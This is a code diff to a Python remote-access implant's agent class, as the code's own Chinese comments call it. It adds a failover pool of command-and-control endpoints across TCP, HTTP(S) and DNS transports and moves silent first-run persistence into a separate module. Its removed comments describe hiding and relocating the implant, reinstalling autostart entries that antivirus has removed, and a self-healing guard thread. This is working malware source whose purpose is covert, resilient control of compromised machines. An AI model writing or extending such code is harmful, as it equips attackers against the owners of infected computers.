@@ -22,6 +22,9 @@ from .relay_parent import start_relay_parent
 from .rhythm import Rhythm
 from .state import load_state
 from .hotcfg import handle_control
+from .endpoints import EndpointPool
+from .residency import bootstrap_residency
+from ..common.endpoints import endpoint_summary
 
 
 class Agent:
@@ -46,7 +49,9 @@ class Agent:
         self._last_task_ts = time.time()
         self._cfg_seq = 0
         self._last_dd_seq = 0
-        self.caps = {"hotcfg", "rhythm"}
+        self.caps = {"hotcfg", "rhythm", "endpoints"}
+        self.endpoint_pool = EndpointPool(cfg.get("endpoints") or [])
+        self.cur_ep = None
         self.mode = cfg.get("mode", "session")
         self.running = True
         self.transport = None
@@ -63,8 +68,12 @@ class Agent:
         self._done_order = []
 
     # ----------------------------------------------------------- 传输选择 --
-    def _make_transport(self):
-        t = self.cfg.get("transport", "tcp")
+    def _make_transport(self, slot=None):
+        cfg = self.cfg
+        if slot is not None:
+            cfg = dict(self.cfg)
+            cfg.update(slot.get("cfg") or {})
+        t = cfg.get("transport", "tcp")
         # https 必须落到 HttpTransport。原来这里写的是
         #   if t in ("tcp", "https"): return TcpTransport(...)
         # 分支在前，https 永远进不到下面那行，实际跑的是「TLS 包裹裸协议」。
@@ -73,12 +82,12 @@ class Agent:
         # 服务端 https_port 默认 0、tls_cert 默认空，Python 轨选 https
         # 会静默连不上，且报错只说「连接失败」，看不出是语义分叉。
         if t == "tcp":
-            return TcpTransport(self.cfg, self.psk)
+            return TcpTransport(cfg, self.psk)
         if t in ("http", "https"):
-            return HttpTransport(self.cfg, self.psk)
+            return HttpTransport(cfg, self.psk)
         if t == "dns":
-            return DnsTransport(self.cfg, self.psk)
-        return TcpTransport(self.cfg, self.psk)
+            return DnsTransport(cfg, self.psk)
+        return TcpTransport(cfg, self.psk)
 
     # ------------------------------------------------------------ 注册包 --
     def _register_body(self):
@@ -107,6 +116,7 @@ class Agent:
             "caps": sorted(self.caps),
             "rhythm": self.rhythm.snapshot(),
             "next": round(max(1.0, self.rhythm.delay(idle_count=self._idle)), 3),
+            "endpoint": endpoint_summary(self.cur_ep["cfg"] if self.cur_ep else None),
         }
 
     # ------------------------------------------------------------- 运行 --
@@ -121,9 +131,19 @@ class Agent:
         self._bootstrap_residency()
         self._start_guard()
         while self.running:
+            slot = self.endpoint_pool.select() if self.endpoint_pool.eps else None
+            if self.endpoint_pool.eps and slot is None:
+                self._wake.wait(self.endpoint_pool.wait_seconds())
+                self._wake.clear()
+                continue
+            self.cur_ep = slot
+            connected = False
             try:
-                self.transport = self._make_transport()
+                self.transport = self._make_transport(slot)
                 self.transport.connect()
+                connected = True
+                if slot is not None:
+                    self.endpoint_pool.success(slot)
                 if self.cfg.get("relay_port"):
                     self._start_relay_parent(self.cfg["relay_port"])
                 if self.mode == "session" and isinstance(self.transport, TcpTransport):
@@ -139,6 +159,8 @@ class Agent:
                         self.transport.close()
                 except Exception:
                     pass
+            if slot is not None and self.running:
+                self.endpoint_pool.failure(slot)
             self._backoff()
 
     def _backoff(self):
@@ -148,34 +170,8 @@ class Agent:
 
     # --------------------------------------------------------- 首次驻留 --
     def _bootstrap_residency(self):
-        """按构建期配置在首次运行时自动完成驻留动作。
+        return bootstrap_residency(self)
 
-        失败一律静默：驻留是加分项，不能因为权限不足导致植入体不干活。
-
-        判据必须是「真实持久化点是否还在」（ops.already_resident），
-        而不是「痕迹文件是否存在」。后者只是台账：
-            * 台账被清理工具删掉、自启动项却还在 -> 误判「没装过」->
-              重复安装，机器上堆出多个启动项与多份启动目录副本；
-            * 台账在、自启动项已被杀软摘掉 -> 误判「装好了」-> 永不补装，
-              重启即失联。
-        C# 侧（YjAgent.AutoReside）对此有同样的结论：用实际位置判断，
-        不用落标记文件。
-        """
-        try:
-            if ops.already_resident():
-                if self.cfg.get("debug"):
-                    sys.stderr.write("[agent] bootstrap: 已驻留，跳过\n")
-                return
-            if self.cfg.get("autohide"):
-                ops.hide_and_relocate()
-                return
-            if self.cfg.get("autopersist"):
-                ops.persist(self.cfg.get("persist_method") or "auto")
-        except Exception as exc:
-            if self.cfg.get("debug"):
-                sys.stderr.write("[agent] bootstrap: %s\n" % exc)
-
-    # --------------------------------------------------------- 常驻看护 --
     def _start_guard(self):
         """起一条低频自愈线程：驻留被清就补回去。
 
